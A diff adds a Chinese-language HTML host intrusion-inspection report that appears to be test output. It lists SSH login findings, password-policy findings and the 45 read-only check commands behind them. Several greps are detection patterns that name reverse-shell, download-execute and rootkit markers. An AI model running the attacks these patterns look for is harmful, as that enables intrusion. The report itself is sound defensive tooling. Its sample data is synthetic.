+          <div class="advice"><div class="f-label">处置建议</div><p>如主机对公网开放则属常见扫描爆破，建议收敛暴露面、限制来源 IP、禁用口令登录；若某 IP 失败后成功登录请按高危处置。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-INFO" id="f-LOG-001" data-sev="INFO">
+        <div class="f-head"><span class="badge b-info">提示</span><span class="f-id">LOG-001</span><span class="f-title">SSH 成功登录记录统计（最近 2 条 Accepted）</span></div>
+        <div class="f-body">
+          <div class="f-label">说明与证据</div>
+          <pre>1      次  47.100.1.2  root
+1      次  10.0.0.5  root
+--- 最近 6 条明细 ---
+Dec 16 09:02:00 testhost sshd[1011]: Accepted password for root from 47.100.1.2 port 40011 ssh2
+Dec 16 09:05:00 testhost sshd[1030]: Accepted publickey for root from 10.0.0.5 port 51000 ssh2: RSA SHA256:test</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>逐条核对登录来源 IP、账号与时间是否与实际运维相符；root 直接登录与陌生来源 IP 应重点确认，必要时修改口令、清理公钥并封禁来源。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <section class="module" data-mod="BAS">
+    <div class="module-head">
+      <span class="mod-chip">BAS</span>
+      <h3>安全基线配置</h3>
+      <span class="mod-sub">SELinux/AppArmor、SSH 服务配置、口令策略、审计服务</span>
+      <span class="mod-badges"><span class="mini l">低危 3</span></span>
+    </div>
+    <div class="mod-body">
+      <article class="finding sev-LOW" id="f-BAS-001" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">BAS-001</span><span class="f-title">AppArmor 未启用</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>aa-status --enabled 返回未启用</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>建议启用 AppArmor 并为关键服务加载配置文件。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-LOW" id="f-BAS-002" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">BAS-002</span><span class="f-title">口令最长有效期设置过长（PASS_MAX_DAYS=99999）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>login.defs: PASS_MAX_DAYS 99999</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>建议设置不超过 90 天并配合口令复杂度策略（pwquality/PAM）。</p></div>
+        </div>
+      </article>
+      <article class="finding sev-LOW" id="f-BAS-003" data-sev="LOW">
+        <div class="f-head"><span class="badge b-low">低危</span><span class="f-id">BAS-003</span><span class="f-title">口令最短使用期限为 0（PASS_MIN_DAYS=0）</span></div>
+        <div class="f-body">
+          <div class="f-label">证据</div>
+          <pre>login.defs: PASS_MIN_DAYS 0</pre>
+          <div class="advice"><div class="f-label">处置建议</div><p>允许用户立即反复改密以绕过历史口令限制，建议设置为 1 天以上。</p></div>
+        </div>
+      </article>
+      <div class="mod-empty-filter" style="display:none">当前筛选条件下本模块无匹配项。</div>
+    </div>
+  </section>
+
+  <h2 class="sec" id="sec-checks">三、已执行的排查命令清单<span class="en">Executed Checks &amp; Commands</span></h2>
+  <div class="tbl-wrap">
+    <div class="chead">共 45 项检查：<span class="chip ok">已执行 42</span> <span class="chip skip">跳过 3</span>　（命令中特征正则较长时以说明性文字表示，完整命令记录见 commands.log）</div>
+    <table class="tbl">
+      <thead><tr><th style="width:78px">编号</th><th style="width:52px">模块</th><th style="width:250px">检查项</th><th>执行命令 / 判定方式</th><th style="width:110px">状态</th></tr></thead>
+      <tbody>
+        <tr><td class="mono">SYS-01</td><td class="mono">SYS</td><td>主机名、发行版、内核与当前用户信息</td><td class="mono">hostname; cat /etc/os-release; uname -a; id; uptime</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">SYS-02</td><td class="mono">SYS</td><td>启动时间、内存、CPU 与磁盘使用情况</td><td class="mono">uptime -s; free -m; nproc; df -hT -l</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">SYS-03</td><td class="mono">SYS</td><td>虚拟化与容器环境识别</td><td class="mono">systemd-detect-virt; cat /proc/1/cgroup; ls -la /.dockerenv /run/.containerenv</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-01</td><td class="mono">ACC</td><td>账号枚举与 UID=0 特权账号检查</td><td class="mono">awk -F: '{print $1":"$3":"$6":"$7}' /etc/passwd</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-02</td><td class="mono">ACC</td><td>空口令账号与弱哈希算法检查</td><td class="mono">awk -F: '($2==""){print $1}' /etc/shadow</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-03</td><td class="mono">ACC</td><td>账号文件（passwd/shadow/group）变更时间与权限检查</td><td class="mono">stat /etc/passwd /etc/shadow /etc/group; diff /etc/passwd- /etc/passwd</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-04</td><td class="mono">ACC</td><td>特权组成员与 sudoers 配置检查</td><td class="mono">grep -E '^(sudo|wheel|adm|root|docker|disk):' /etc/group; grep -rnE 'NOPASSWD|ALL=\(ALL' /etc/sudoers /etc/sudoers.d</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-05</td><td class="mono">ACC</td><td>PAM 配置异常引用与近期修改检查</td><td class="mono">grep -rnE 'pam_(exec|script)' /etc/pam.d /etc/security; find /etc/pam.d /lib/security -mtime -7</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-06</td><td class="mono">ACC</td><td>SSH 授权公钥（authorized_keys）与 ~/.ssh 配置检查</td><td class="mono">cat /root/.ssh/authorized_keys /home/*/.ssh/authorized_keys; ls -la ~/.ssh</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-07</td><td class="mono">ACC</td><td>近期登录成功/失败记录分析（last / lastb / who / lastlog）</td><td class="mono">last -w -n 25; lastb -w -n 15; who -u; lastlog</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">ACC-08</td><td class="mono">ACC</td><td>主机信任配置（.rhosts / hosts.equiv）检查</td><td class="mono">ls -la /etc/hosts.equiv /root/.rhosts /home/*/.rhosts 2&gt;/dev/null</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PRO-01</td><td class="mono">PRO</td><td>进程快照采集与 CPU/内存占用 TOP 进程</td><td class="mono">ps -eww -eo pid,ppid,user,uid,stat,lstart,etime,pcpu,pmem,rss,args --sort=-pcpu</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PRO-02</td><td class="mono">PRO</td><td>可疑进程命令行特征匹配（反弹 Shell / 挖矿 / 下载执行 / 隧道代理 / 扫描工具）</td><td class="mono">ps -eww -eo pid,user,args | grep -Ei '&lt;反弹Shell|挖矿|下载执行|隧道|扫描工具 特征正则&gt;'</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PRO-03</td><td class="mono">PRO</td><td>进程可执行文件（exe）与工作目录异常检查：已删除 / memfd / 临时目录 / 内核线程伪装</td><td class="mono">ls -l /proc/[0-9]*/exe; ls -l /proc/[0-9]*/cwd</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PRO-04</td><td class="mono">PRO</td><td>进程环境变量异常检查（LD_PRELOAD / BASH_ENV / HISTFILE 篡改）</td><td class="mono">grep -al "LD_PRELOAD=" /proc/[0-9]*/environ; grep -al "HISTFILE=/dev/null" /proc/[0-9]*/environ</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PRO-05</td><td class="mono">PRO</td><td>内核模块（lsmod）异常检查</td><td class="mono">lsmod; grep -Ei "rootkit|diamorphine|reptile|knark|...（Rootkit 模块名）" /proc/modules</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PRO-06</td><td class="mono">PRO</td><td>内核关键参数检查（core_pattern / modprobe 劫持）</td><td class="mono">cat /proc/sys/kernel/core_pattern /proc/sys/kernel/modprobe /proc/sys/kernel/randomize_va_space</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">NET-01</td><td class="mono">NET</td><td>监听端口与所属进程检查</td><td class="mono">ss -tulnp   # 无 ss 时自动回退 netstat -tulnp</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">NET-02</td><td class="mono">NET</td><td>已建立网络连接与外联分析（公网连接 / 可疑进程外联）</td><td class="mono">ss -tanp state established   # 回退 netstat -antp</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">NET-03</td><td class="mono">NET</td><td>hosts 文件、DNS、路由、IP 转发与网卡混杂模式检查</td><td class="mono">cat /etc/resolv.conf /etc/hosts; ip route; cat /proc/sys/net/ipv4/ip_forward; ip -o link</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">NET-04</td><td class="mono">NET</td><td>防火墙运行状态与 iptables/nftables NAT、转发规则检查</td><td class="mono">systemctl is-active firewalld ufw; ufw status; iptables -S; iptables -t nat -S; nft list ruleset</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PER-01</td><td class="mono">PER</td><td>计划任务检查：用户 crontab、/etc/crontab、/etc/cron.d、/etc/cron.{hourly,daily,weekly,monthly}</td><td class="mono">cat /etc/crontab /etc/cron.d/* /var/spool/cron/*; crontab -l</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PER-02</td><td class="mono">PER</td><td>at 一次性计划任务检查</td><td class="mono">atq; ls -la /var/spool/cron/atjobs</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PER-03</td><td class="mono">PER</td><td>systemd 服务单元与定时器检查（可疑 ExecStart、非标准路径、近期修改）</td><td class="mono">systemctl list-units --type=service --state=running; find /etc/systemd/system -name "*.service" -mtime -N; grep -rn "ExecStart=" /etc/systemd/system /usr/lib/systemd/system ...</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PER-04</td><td class="mono">PER</td><td>启动脚本检查：/etc/rc.local、/etc/init.d 近期修改与可疑命令</td><td class="mono">for f in /etc/rc.local /etc/rc.d/rc.local /etc/init.d/*; do stat $f; grep -Ei "curl|wget|base64|/dev/tcp|nc -e|bash -i" $f; done</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PER-05</td><td class="mono">PER</td><td>Shell 启动脚本检查：/etc/profile、/etc/bashrc、profile.d、用户 ~/.bashrc 等</td><td class="mono">grep -nEi "&lt;可疑特征&gt;" /etc/profile /etc/bashrc /etc/profile.d/*.sh /root/.bashrc /home/*/.bashrc</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">PER-06</td><td class="mono">PER</td><td>udev 规则持久化检查（RUN 执行动作 / 近期修改）</td><td class="mono">grep -rnE "RUN.*(curl|wget|/tmp/|/dev/shm|sh -c)" /etc/udev/rules.d /lib/udev/rules.d /usr/lib/udev/rules.d</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-01</td><td class="mono">FILE</td><td>关键目录近期变更文件扫描（系统二进制目录、/etc、/opt、/srv 等）</td><td class="mono">find /bin /sbin /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin /usr/lib /etc /opt /srv -xdev -type f -mtime -7</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-02</td><td class="mono">FILE</td><td>系统关键文件完整性校验（rpm -Va 摘要不一致 / dpkg -V）</td><td class="mono">rpm -Va --nomtime --noscripts | grep -E "^..5"; dpkg -V</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-03</td><td class="mono">FILE</td><td>临时目录（/tmp、/var/tmp、/dev/shm）可执行文件、ELF 样本与可疑脚本检查</td><td class="mono">find /tmp /var/tmp /dev/shm -type f -ls; 对 ELF 文件头 7f454c46 判定; grep -Ei "&lt;可疑执行特征&gt;" /tmp/*</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-04</td><td class="mono">FILE</td><td>SUID/SGID 文件检查（非常规位置、shell/工具副本、近期变更、非基线程序）</td><td class="mono">find / -xdev -type f \( -perm -4000 -o -perm -2000 \) -printf "%m\t%u\t%T@\t%p\n"</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-05</td><td class="mono">FILE</td><td>关键文件权限、/etc 及其他用户可写文件、无属主文件检查</td><td class="mono">ls -ld /etc /etc/passwd /etc/shadow /etc/sudoers ...; find /etc -type f -perm -0002; find /tmp /var/www /home -nouser -o -nogroup</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-06</td><td class="mono">FILE</td><td>根目录隐藏目录、临时目录隐藏文件与异常命名文件检查</td><td class="mono">find / -maxdepth 1 -name ".*"; find /tmp /var/tmp /dev/shm -name ".*"</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">FILE-07</td><td class="mono">FILE</td><td>Webshell 内容特征、敏感文件名与上传目录可执行脚本扫描</td><td class="mono">grep -rIlEi --include="*.php|*.jsp|*.asp|*.aspx..." "&lt;Webshell 特征正则&gt;" &lt;WEBROOT&gt;; find &lt;WEBROOT&gt; -iregex ".*/(shell|cmd|webshell|...).(php|jsp|asp)"</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">RTK-01</td><td class="mono">RTK</td><td>动态链接器预加载与库搜索路径劫持检查（/etc/ld.so.preload、/etc/ld.so.conf.d）</td><td class="mono">ls -la /etc/ld.so.preload; cat /etc/ld.so.preload; grep -rnE "(/tmp/|/dev/shm/|/var/tmp/|/home/)" /etc/ld.so.conf /etc/ld.so.conf.d</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">RTK-02</td><td class="mono">RTK</td><td>隐藏进程检测（/proc 目录与 ps 进程列表比对）</td><td class="mono">ls -d /proc/[0-9]* | sed "s#/proc/##" | sort -n &gt; proc.txt; ps -eo pid= | sort -n &gt; ps.txt; comm -23 proc.txt ps.txt</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">RTK-03</td><td class="mono">RTK</td><td>/dev 目录非常规普通文件与常见 Rootkit 文件检查</td><td class="mono">find /dev -xdev -type f; ls /usr/lib/libprocesshider.so 等</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">LOG-01</td><td class="mono">LOG</td><td>系统日志文件完整性与可用性检查（secure/auth.log、messages、wtmp、btmp、lastlog）</td><td class="mono">ls -l /var/log/secure /var/log/auth.log /var/log/messages /var/log/syslog /var/log/wtmp /var/log/btmp /var/log/lastlog</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">LOG-02</td><td class="mono">LOG</td><td>SSH 认证日志分析：登录成功/失败统计、爆破后成功登录迹象、账号变更、口令修改、sudo 敏感命令</td><td class="mono">grep -aE 'Accepted |Failed password|Invalid user|useradd|passwd changed|sudo:.*COMMAND=' /var/log/secure 或 auth.log</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">LOG-03</td><td class="mono">LOG</td><td>计划任务执行日志（cron）中的可疑命令检查</td><td class="mono">grep -aE 'CMD \(' /var/log/cron /var/log/syslog /var/log/messages | grep -Ei 'curl|wget|base64|/tmp/|/dev/shm|nc '</td><td><span class="chip skip">跳过：未找到 cron/syslog/messages 日志文件</span></td></tr>
+        <tr><td class="mono">LOG-04</td><td class="mono">LOG</td><td>用户命令历史检查（.bash_history/.zsh_history 等）：可疑命令、历史被清空或指向 /dev/null</td><td class="mono">grep -nEi "&lt;可疑特征&gt;" /root/.*history /home/*/.*history; ls -la /root/.*history</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">BAS-01</td><td class="mono">BAS</td><td>SELinux / AppArmor 强制访问控制状态检查</td><td class="mono">getenforce; sestatus; aa-status</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">BAS-02</td><td class="mono">BAS</td><td>SSH 服务安全配置检查（root 登录、口令登录、空口令、AuthorizedKeysFile、转发等）</td><td class="mono">sshd -T | grep -E "^(permitrootlogin|passwordauthentication|permitemptypasswords|authorizedkeysfile|permituserenvironment|gatewayports|allowtcpforwarding|port)"; cat /etc/ssh/sshd_config</td><td><span class="chip skip">跳过：未检测到 OpenSSH 服务端</span></td></tr>
+        <tr><td class="mono">BAS-03</td><td class="mono">BAS</td><td>口令策略（/etc/login.defs、pwquality）与内核 ASLR 参数检查</td><td class="mono">grep -E "^(PASS_MAX_DAYS|PASS_MIN_DAYS|PASS_MIN_LEN|PASS_WARN_AGE)" /etc/login.defs; cat /etc/security/pwquality.conf; cat /proc/sys/kernel/randomize_va_space</td><td><span class="chip ok">已执行</span></td></tr>
+        <tr><td class="mono">BAS-04</td><td class="mono">BAS</td><td>审计服务（auditd）与系统日志服务运行状态检查</td><td class="mono">systemctl is-active auditd rsyslog systemd-journald; auditctl -l</td><td><span class="chip skip">跳过：systemctl 无返回（非 systemd 运行环境）</span></td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2 class="sec" id="sec-evidence">四、原始证据索引<span class="en">Evidence Files</span></h2>
+  <div class="tbl-wrap">
+    <div class="chead">以下文件保存在报告同目录的 <b>evidence/</b> 子目录中，为各检查项原始命令输出（只读采集，未做修改）。</div>
+    <table class="tbl">
+      <thead><tr><th style="width:230px">证据文件</th><th style="width:90px">大小</th><th>内容说明（采集命令）</th></tr></thead>
+      <tbody>
+        <tr><td class="mono">01_sys_info.txt</td><td class="mono">4.0K</td><td class="mono">hostname; echo "---os-release---"; cat /etc/os-release 2&gt;/dev/null; echo "---uname---"; uname -a; echo "---id---"; id; echo "---uptime---"; uptime; echo "---date---"; date "+%F %T %Z"</td></tr>
+        <tr><td class="mono">01_sys_resource.txt</td><td class="mono">4.0K</td><td class="mono">uptime -s 2&gt;/dev/null; echo "---mem---"; free -m 2&gt;/dev/null; echo "---cpu---"; nproc 2&gt;/dev/null; echo "---disk---"; df -hT -l 2&gt;/dev/null | head -n 40</td></tr>
+        <tr><td class="mono">01_sys_virt.txt</td><td class="mono">4.0K</td><td class="mono">systemd-detect-virt 2&gt;/dev/null; echo "---cgroup---"; head -n 5 /proc/1/cgroup 2&gt;/dev/null; echo "---container-files---"; ls -la /.dockerenv /run/.containerenv 2&gt;/dev/null; echo "---ip---"; hostname -I 2&gt;/dev/null</td></tr>
+        <tr><td class="mono">02_acc_change.txt</td><td class="mono">4.0K</td><td class="mono">stat -c "%y  %a  %U:%G  %n" /etc/passwd /etc/shadow /etc/group /etc/gshadow /etc/sudoers 2&gt;/dev/null; echo "---passwd diff (passwd- vs passwd)---"; diff /etc/passwd- /etc/passwd 2&gt;/dev/null | head -n 40; echo "---recent </td></tr>
+        <tr><td class="mono">02_acc_logins.txt</td><td class="mono">4.0K</td><td class="mono">echo "---last---"; last -w -n 25 2&gt;/dev/null; echo "---lastb---"; lastb -w -n 15 2&gt;/dev/null; echo "---who---"; who -u 2&gt;/dev/null; echo "---lastlog---"; lastlog 2&gt;/dev/null | grep -v "Never logged in" | tail -n 20</td></tr>
+        <tr><td class="mono">02_acc_pam.txt</td><td class="mono">4.0K</td><td class="mono">grep -rnE "pam_(exec|script)" /etc/pam.d /etc/security 2&gt;/dev/null | grep -vE "^[^:]+:[0-9]+:[[:space:]]*#" | head -n 30; echo "---recent pam files---"; find /etc/pam.d /etc/security -type f -mtime -7 2&gt;/dev/null | head </td></tr>
+        <tr><td class="mono">02_acc_passwd.txt</td><td class="mono">4.0K</td><td class="mono">cat /etc/passwd</td></tr>
+        <tr><td class="mono">02_acc_rhosts.txt</td><td class="mono">4.0K</td><td class="mono">ls -la /etc/hosts.equiv /root/.rhosts /home/*/.rhosts ~/.rhosts 2&gt;/dev/null; echo "---content---"; cat /etc/hosts.equiv /root/.rhosts /home/*/.rhosts 2&gt;/dev/null</td></tr>
+        <tr><td class="mono">02_acc_shadow_meta.txt</td><td class="mono">4.0K</td><td class="mono">ls -la /etc/shadow /etc/passwd /etc/group 2&gt;/dev/null; echo "---"; awk -F: '{print $1 "\tlen=" length($2) "\tlastchg=" $3}' /etc/shadow 2&gt;/dev/null | head -n 80</td></tr>
+        <tr><td class="mono">02_acc_sshkeys.txt</td><td class="mono">4.0K</td><td class="mono">for h in /root /home/*; do [ -d "$h/.ssh" ] || continue; echo "=== $h/.ssh ==="; ls -la "$h/.ssh" 2&gt;/dev/null; for f in "$h/.ssh/authorized_keys" "$h/.ssh/authorized_keys2" "$h/.ssh/rc" "$h/.ssh/config"; do [ -f "$f" ] &amp;</td></tr>
+        <tr><td class="mono">02_acc_sudo.txt</td><td class="mono">4.0K</td><td class="mono">echo "---privileged groups---"; grep -E "^(sudo|wheel|adm|root|docker|disk|admin|lxd):" /etc/group 2&gt;/dev/null; echo "---sudoers---"; grep -vE "^[[:space:]]*(#|$)" /etc/sudoers 2&gt;/dev/null | head -n 60; echo "---sudoers.</td></tr>
+        <tr><td class="mono">03_proc_environ.txt</td><td class="mono">4.0K</td><td class="mono">for k in LD_PRELOAD= BASH_ENV= HISTFILE=/dev/null HISTSIZE=0; do echo "--- $k ---"; grep -al "$k" /proc/[0-9]*/environ 2&gt;/dev/null | head -n 30; done</td></tr>
+        <tr><td class="mono">03_proc_exe.txt</td><td class="mono">8.0K</td><td class="mono">ls -l /proc/[0-9]*/exe 2&gt;/dev/null | grep -- "-&gt;" | head -n 400; echo "---cwd---"; ls -l /proc/[0-9]*/cwd 2&gt;/dev/null | grep -- "-&gt;" | head -n 400</td></tr>
+        <tr><td class="mono">03_proc_kernel.txt</td><td class="mono">4.0K</td><td class="mono">echo "core_pattern=$(cat /proc/sys/kernel/core_pattern 2&gt;/dev/null)"; echo "modprobe=$(cat /proc/sys/kernel/modprobe 2&gt;/dev/null)"; echo "randomize_va_space=$(cat /proc/sys/kernel/randomize_va_space 2&gt;/dev/null)"; echo "</td></tr>
+        <tr><td class="mono">03_proc_lsmod.txt</td><td class="mono">4.0K</td><td class="mono">lsmod 2&gt;/dev/null; echo "---suspicious match---"; grep -Ei "diamorphine|rootkit|hideme|reptile|knark|adore|scmkit|kbeast|suterusu|beurk|cleanfd|ephialtes|m0dule|the_hammer|weaver|enyelkm|azazel|bdvl|vlany|jynx|umbreon" /</td></tr>
+        <tr><td class="mono">03_proc_snapshot.txt</td><td class="mono">20K</td><td class="mono">ps -eww -eo pid,ppid,user,uid,stat,lstart,etime,pcpu,pmem,rss,args --sort=-pcpu 2&gt;/dev/null | head -n 120</td></tr>
+        <tr><td class="mono">04_net_config.txt</td><td class="mono">4.0K</td><td class="mono">echo "---resolv.conf---"; cat /etc/resolv.conf 2&gt;/dev/null; echo "---hosts---"; cat /etc/hosts 2&gt;/dev/null; echo "---route---"; ip route 2&gt;/dev/null || route -n 2&gt;/dev/null; echo "---ip_forward---"; cat /proc/sys/net/ipv</td></tr>
+        <tr><td class="mono">04_net_conn.txt</td><td class="mono">4.0K</td><td class="mono">if command -v ss &gt;/dev/null 2&gt;&amp;1; then ss -tanp state established 2&gt;/dev/null; elif command -v netstat &gt;/dev/null 2&gt;&amp;1; then netstat -antp 2&gt;/dev/null | grep -E "ESTABLISHED|Proto"; else echo NO_TOOL; fi</td></tr>
+        <tr><td class="mono">04_net_fw.txt</td><td class="mono">4.0K</td><td class="mono">echo "---firewalld---"; systemctl is-active firewalld 2&gt;/dev/null; echo "---ufw---"; ufw status 2&gt;/dev/null | head -n 20; echo "---iptables filter---"; iptables -S 2&gt;/dev/null | head -n 150; echo "---iptables nat---"; ip</td></tr>
+        <tr><td class="mono">04_net_listen_summary.txt</td><td class="mono">4.0K</td><td class="mono">（汇总类证据输出）</td></tr>
+        <tr><td class="mono">04_net_listen.txt</td><td class="mono">4.0K</td><td class="mono">if command -v ss &gt;/dev/null 2&gt;&amp;1; then ss -tulnp 2&gt;/dev/null; elif command -v netstat &gt;/dev/null 2&gt;&amp;1; then netstat -tulnp 2&gt;/dev/null; else echo NO_TOOL; fi</td></tr>
+        <tr><td class="mono">05_per_at.txt</td><td class="mono">4.0K</td><td class="mono">echo "---atq---"; atq 2&gt;/dev/null; echo "---atjob files---"; ls -la /var/spool/cron/atjobs /var/spool/at /var/spool/atjobs 2&gt;/dev/null; echo "---content---"; for j in /var/spool/cron/atjobs/* /var/spool/at/* /var/spool/a</td></tr>
+        <tr><td class="mono">05_per_cron.txt</td><td class="mono">4.0K</td><td class="mono">echo "---crontab -l (current user)---"; crontab -l 2&gt;/dev/null | head -n 50; echo "---cron files---"; for f in /etc/crontab /etc/cron.d/* /etc/cron.hourly/* /etc/cron.daily/* /etc/cron.weekly/* /etc/cron.monthly/* /var/s</td></tr>
+        <tr><td class="mono">05_per_init.txt</td><td class="mono">8.0K</td><td class="mono">for f in /etc/rc.local /etc/rc.d/rc.local /etc/init.d/* /etc/init/*.conf; do [ -f "$f" ] || continue; echo "=== $f  (mtime: $(stat -c %y "$f" 2&gt;/dev/null | cut -d. -f1)) ==="; cut -c1-300 "$f" 2&gt;/dev/null | head -n 30; d</td></tr>
+        <tr><td class="mono">05_per_profile.txt</td><td class="mono">8.0K</td><td class="mono">for f in /etc/profile /etc/bashrc /etc/bash.bashrc /etc/profile.d/*.sh /etc/zsh/zshrc /etc/zshrc /etc/environment /etc/zprofile; do [ -f "$f" ] || continue; echo "=== $f  (mtime: $(stat -c %y "$f" 2&gt;/dev/null | cut -d. -</td></tr>
+        <tr><td class="mono">05_per_systemd.txt</td><td class="mono">4.0K</td><td class="mono">echo "---running services---"; systemctl list-units --type=service --state=running --no-pager --no-legend 2&gt;/dev/null | head -n 120; echo "---timers---"; systemctl list-timers --all --no-pager --no-legend 2&gt;/dev/null | h</td></tr>
+        <tr><td class="mono">05_per_udev.txt</td><td class="mono">4.0K</td><td class="mono">echo "---suspicious udev RUN---"; grep -rnE "RUN[[:alnum:]_]*[[:space:]]*\+?=" /etc/udev/rules.d /lib/udev/rules.d /usr/lib/udev/rules.d 2&gt;/dev/null | grep -Ei "(curl|wget|/tmp/|/var/tmp/|/dev/shm/|sh[[:space:]]+-c|bash|</td></tr>
+        <tr><td class="mono">06_file_hidden.txt</td><td class="mono">4.0K</td><td class="mono">echo "---root hidden---"; find / -maxdepth 1 -name ".*" ! -name "." ! -name ".." 2&gt;/dev/null | head -n 30; echo "---tmp hidden---"; find /tmp /var/tmp /dev/shm -maxdepth 3 -name ".*" ! -name "." 2&gt;/dev/null | head -n 40;</td></tr>
+        <tr><td class="mono">06_file_integrity.txt</td><td class="mono">12K</td><td class="mono">if command -v rpm &gt;/dev/null 2&gt;&amp;1; then echo "---rpm -Va (digest mismatch)---"; rpm -Va --nomtime --noscripts 2&gt;/dev/null | grep -E "^..5" | head -n 200; elif command -v dpkg &gt;/dev/null 2&gt;&amp;1; then echo "---dpkg -V---"; d</td></tr>
+        <tr><td class="mono">06_file_perm.txt</td><td class="mono">4.0K</td><td class="mono">echo "---critical perms---"; ls -ld /etc /etc/passwd /etc/shadow /etc/group /etc/sudoers /etc/ssh/sshd_config /etc/crontab /root 2&gt;/dev/null; echo "---world-writable in /etc---"; find /etc -xdev -type f -perm -0002 2&gt;/de</td></tr>
+        <tr><td class="mono">06_file_recent.txt</td><td class="mono">4.0K</td><td class="mono">find /bin /sbin /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin /usr/local/lib /usr/lib /usr/lib64 /etc /opt /srv /tmp /var/tmp /dev/shm -xdev -type f -mtime -7 -printf "%TY-%Tm-%Td %TH:%TM  %u  %6s  %p\n" 2&gt;/dev/null </td></tr>
+        <tr><td class="mono">06_file_suid.txt</td><td class="mono">4.0K</td><td class="mono">find / -xdev \( -path /proc -o -path /sys -o -path /dev -o -path /run -o -path /var/lib -o -path /var/cache -o -path /snap \) -prune -o -type f \( -perm -4000 -o -perm -2000 \) -printf "%m\t%u\t%T@\t%p\n" 2&gt;/dev/null; fo</td></tr>
+        <tr><td class="mono">06_file_tmp.txt</td><td class="mono">32K</td><td class="mono">find /tmp /var/tmp /dev/shm -xdev \( -type f -o -type l \) -printf "%M %u %6s  %TY-%Tm-%Td %TH:%TM  %p -&gt; %l\n" 2&gt;/dev/null | head -n 300</td></tr>
+        <tr><td class="mono">06_file_webshell.txt</td><td class="mono">4.0K</td><td class="mono">（汇总类证据输出）</td></tr>
+        <tr><td class="mono">07_rtk_dev.txt</td><td class="mono">4.0K</td><td class="mono">echo "---regular files under /dev---"; find /dev -xdev -type f -printf "%M %u %6s  %TY-%Tm-%Td %TH:%TM  %p\n" 2&gt;/dev/null | head -n 40; echo "---common rootkit files---"; ls -la /usr/lib/libprocesshider.so /usr/local/lib</td></tr>
+        <tr><td class="mono">07_rtk_preload.txt</td><td class="mono">4.0K</td><td class="mono">echo "---ld.so.preload---"; ls -la /etc/ld.so.preload 2&gt;/dev/null || echo "NOT_EXISTS"; cat /etc/ld.so.preload 2&gt;/dev/null; echo "---ld.so.conf / ld.so.conf.d---"; cat /etc/ld.so.conf 2&gt;/dev/null; ls -la /etc/ld.so.conf.</td></tr>
+        <tr><td class="mono">08_log_auth.txt</td><td class="mono">4.0K</td><td class="mono">LOG=""; [ -r /var/log/secure ] &amp;&amp; LOG=/var/log/secure; [ -z "$LOG" ] &amp;&amp; [ -r /var/log/auth.log ] &amp;&amp; LOG=/var/log/auth.log; [ -z "$LOG" ] &amp;&amp; { echo NO_AUTHLOG; exit 0; }; echo "AUTHLOG=$LOG"; echo "---Accepted (last 60)--</td></tr>
